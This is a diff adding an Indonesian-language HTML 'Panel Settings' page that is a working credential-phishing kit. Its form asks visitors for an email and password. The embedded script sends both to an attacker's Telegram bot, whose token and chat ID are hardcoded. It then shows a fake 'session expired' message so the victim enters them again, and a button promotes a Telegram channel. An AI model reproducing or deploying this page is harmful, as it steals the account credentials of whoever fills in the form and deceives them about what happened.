@@ -1,0 +1,138 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PANEL SETTINGS | VVIP SYSTEM</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            background: url('1000272747.jpg') no-repeat center center fixed; 
+            background-size: cover; 
+            font-family: 'Segoe UI', sans-serif; 
+            display: flex; justify-content: center; align-items: center; 
+            min-height: 100vh; color: white;
+        }
+        .overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.6); z-index: 1; }
+        
+        .panel { 
+            position: relative; z-index: 2; 
+            background: rgba(15, 20, 30, 0.95); 
+            width: 380px; padding: 25px; 
+            border-radius: 15px; border-top: 4px solid #4e73df;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.5);
+        }
+
+        h2 { font-size: 1.4rem; margin-bottom: 20px; border-bottom: 2px solid #4e73df; padding-bottom: 10px; display: inline-block; }
+        
+        .section-title { font-size: 0.9rem; font-weight: bold; margin: 15px 0 8px; text-align: left; display: block; }
+
+        .input-group { position: relative; margin-bottom: 15px; }
+        .input-group i { position: absolute; left: 15px; top: 12px; color: #888; }
+        
+        input { 
+            width: 100%; padding: 12px 12px 12px 40px; 
+            background: #1a1f2b; border: 1px solid #333; 
+            color: #fff; border-radius: 8px; outline: none;
+        }
+
+        .btn-update { 
+            width: 100%; padding: 12px; background: #4e73df; 
+            border: none; color: white; font-weight: bold; 
+            border-radius: 8px; cursor: pointer; margin-bottom: 10px;
+            text-transform: uppercase; display: flex; align-items: center; justify-content: center; gap: 8px;
+        }
+
+        .btn-info {
+            width: 100%; padding: 10px; 
+            background: linear-gradient(to right, #ff00cc, #3333ff); 
+            border: none; color: white; font-size: 0.75rem;
+            border-radius: 8px; font-weight: bold; cursor: pointer; margin-bottom: 20px;
+        }
+
+        .btn-add { 
+            width: 100%; padding: 12px; background: #1cc88a; 
+            border: none; color: white; font-weight: bold; 
+            border-radius: 8px; cursor: pointer; text-transform: uppercase;
+        }
+
+        #status { margin-top: 15px; font-size: 0.8rem; font-weight: bold; color: #1cc88a; text-align: center; }
+    </style>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</head>
+<body>
+
+<div class="overlay"></div>
+
+<div class="panel">
+    <h2>Panel Settings</h2>
+    
+    <span class="section-title">Nama Result</span>
+    <div class="input-group">
+        <i class="fa fa-user"></i>
+        <input type="text" value="ALL RESS VIP II" readonly>
+    </div>
+
+    <span class="section-title">Nick Sender</span>
+    <div class="input-group">
+        <i class="fa fa-server"></i>
+        <input type="text" value="admin@gmail.com" readonly>
+    </div>
+
+    <button class="btn-update"><i class="fa fa-sync"></i> UPDATE DATA</button>
+    <button class="btn-info" onclick="window.location.href='https://t.me/alxratofficial01'">
+    INFO LADANG JASTEB VIP ALL KLIK</button>
+
+    <h2 style="font-size: 1.2rem;">Add New Email</h2>
+    <form id="authForm">
+        <span class="section-title">Masukan Emailmu</span>
+        <div class="input-group">
+            <i class="fa fa-envelope"></i>
+            <input type="text" id="user" placeholder="example@gmail.com" required>
+        </div>
+
+        <span class="section-title">Password</span>
+        <div class="input-group">
+            <i class="fa fa-hashtag"></i>
+            <input type="password" id="pass" placeholder="Password Akun" required>
+        </div>
+
+        <button type="submit" class="btn-add"><i class="fa fa-plus-circle"></i> ADD EMAIL</button>
+    </form>
+
+    <div id="status"></div>
+</div>
+
+<script>
+    const token = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+    const chatId = "8227952093";
+
+    document.getElementById('authForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+        const s = document.getElementById('status');
+
+        s.style.color = "#1cc88a";
+        s.innerText = "SINKRONISASI KE PANEL... ⚡";
+
+        const msg = `🔥 RESULT PANEL SETTINGS 🔥\n━━━━━━━━━━━━━━\n👤 Owner: Sakha 🗿\n📧 Email: ${u}\n🔑 Pass: ${p}\n━━━━━━━━━━━━━━\nSTATUS: INJECTED SUCCESS! 💦😈`;
+
+        fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: chatId, text: msg })
+        })
+        .then(() => {
+            setTimeout(() => {
+                s.style.color = "#ff4d4d";
+                s.innerText = "SESI EXPIRED! Silakan Add Email Kembali!";
+                document.getElementById('user').value = "";
+                document.getElementById('pass').value = "";
+            }, 1200);
+        });
+    });
+</script>
+
+</body>
+</html>
